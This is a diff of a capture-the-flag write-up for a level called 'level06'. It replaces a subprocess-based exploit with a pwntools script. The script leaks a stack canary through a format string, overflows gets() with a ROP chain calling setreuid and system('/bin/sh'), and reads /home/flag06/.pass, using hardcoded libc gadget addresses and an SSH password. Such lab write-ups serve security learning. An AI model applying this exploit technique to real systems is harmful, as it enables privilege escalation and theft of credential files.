@@ -56,73 +56,50 @@ ROP (same as level05, setreuid first):
 ```
 pop rdi; 1023 ; pop rsi; 1023 ; setreuid ; pop rdi; &"/bin/sh" ; system
 ```
-Gadgets: `pop rdi`=`0x10f78b`, `pop rsi`=dynamic search (`0x110bac`), `setreuid`=`0x1270d0`, `system`=`0x058750`, `/bin/sh`=`0x1cb42f`.
+Gadgets/symbols (hardcoded, ASLR off): `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`.
 
-> **Key constraint**: the canary is **random per process** → leak and use it in the **same process**. Two `echo`s won't do → interactive is required. No pwntools here → implement with `subprocess` + a reader thread.
+> **Key constraint**: the canary is **random per process** → leak and use it in the **same process** (one `shell.process`). pwntools `recvuntil` on the prompts keeps the two stages in sync.
+>
+> **Random-canary flakiness**: ~20% of runs the canary contains a `0x0a`, which `gets()` truncates → that run fails. This is inherent (single-shot, no retry loop); `run_all.sh` retries to absorb it.
 
 ---
 
 ## 5. Exploit
 
 ```python
-#!/usr/bin/env python3
-import struct, sys, subprocess, re, threading, time
-LIBC_PATH="/lib/x86_64-linux-gnu/libc.so.6"; LIBC_BASE=0x7ffff7c00000
-TARGET="/home/level06/3jane"; FLAG_PATH="/home/flag06/.pass"
-UID=1023; CANARY_FMT=b"%15$p"; PAD_TO_CANARY=136; BAD=(0x0a,)
+import re
+from pwn import *
+context.clear(arch='amd64', os='linux')
+context.timeout = 15
 
-def p64(v): return struct.pack("<Q", v)
-def has_bad(a): return any(b in p64(a) for b in BAD)
-def find_gadget(d,pat,base):
-    i=0
-    while True:
-        i=d.find(pat,i+1)
-        if i==-1: raise RuntimeError("no gadget")
-        if not has_bad(base+i): return base+i
+RDI_GADGET = 0x7ffff7d0f84b   # pop rdi ; ret
+RSI_GADGET = 0x7ffff7d10b3d   # pop rsi ; ret
+RET_GADGET = 0x7ffff7d0f84c   # ret  (movaps alignment)
+SETREUID   = 0x7ffff7d27330
+SYSTEM     = 0x7ffff7c58750
+BIN_SH     = 0x7ffff7dcc42f
+UID, PAD   = 1023, 136
 
-libc=open(LIBC_PATH,"rb").read()
-POP_RDI=LIBC_BASE+0x10f78b
-POP_RSI=find_gadget(libc,b"\x5e\xc3",LIBC_BASE)
-SETREUID=LIBC_BASE+0x1270d0; SYSTEM=LIBC_BASE+0x058750; BIN_SH=LIBC_BASE+0x1cb42f
-def rop():
-    return (p64(POP_RDI)+p64(UID)+p64(POP_RSI)+p64(UID)+p64(SETREUID)
-            +p64(POP_RDI)+p64(BIN_SH)+p64(SYSTEM))
+rop  = p64(RDI_GADGET) + p64(UID) + p64(RSI_GADGET) + p64(UID) + p64(SETREUID)
+# rop += p64(RET_GADGET)   # alignment: add this line if system segfaults (0 needed here)
+rop += p64(RDI_GADGET) + p64(BIN_SH) + p64(SYSTEM)
 
-buf=bytearray(); lock=threading.Lock()
-def reader(s):
-    while True:
-        b=s.read(1)
-        if not b: break
-        with lock: buf.extend(b)
-def wait(pat,to=5.0):
-    end=time.time()+to
-    while time.time()<end:
-        with lock:
-            m=re.search(pat,bytes(buf))
-            if m: return m
-        time.sleep(0.02)
-    return None
+shell = ssh(host='localhost', user='level06', port=4242,
+            password='67aaawdq0zcaaf3x57yh6irhvyjv3vs5')
+io = shell.process(['/home/level06/3jane'], env={})
 
-p=subprocess.Popen([TARGET],stdin=subprocess.PIPE,stdout=subprocess.PIPE,
-                   stderr=subprocess.STDOUT,bufsize=0)
-threading.Thread(target=reader,args=(p.stdout,),daemon=True).start()
+# 1) format-string leak of the canary (same process, since it is per-process)
+io.recvuntil(b'Request ID:')
+io.sendline(b'%15$p')
+io.recvuntil(b'Logging:')
+canary = int(re.search(rb'0x[0-9a-fA-F]+', io.recvline()).group(), 16)
 
-# Stage 1: leak canary
-p.stdin.write(CANARY_FMT+b"\n"); p.stdin.flush()
-canary=int(wait(rb"Logging:\s*(0x[0-9a-fA-F]+)").group(1),16)
-sys.stderr.write(f"[+] canary = {hex(canary)}\n")
+# 2) gets() overflow: restore the canary, then ROP
+io.recvuntil(b'Access code:')
+io.sendline(b'A'*PAD + p64(canary) + b'B'*8 + rop)
 
-# Stage 2: overflow with canary restored + ROP
-wait(rb"Access code:",3)
-payload=b"A"*PAD_TO_CANARY + p64(canary) + b"B"*8 + rop()
-p.stdin.write(payload+b"\n"); p.stdin.flush()
-
-# Stage 3: drive the shell
-time.sleep(0.3)
-p.stdin.write(f"id; cat {FLAG_PATH}; echo === DONE ===\n".encode()); p.stdin.flush()
-wait(rb"=== DONE ===",5); time.sleep(0.2)
-with lock: sys.stdout.buffer.write(bytes(buf))
-p.kill()
+io.sendline(b'cat /home/flag06/.pass; exit')
+print(io.recvall(timeout=5).decode(errors='replace'))
 ```
 
 **Result:**
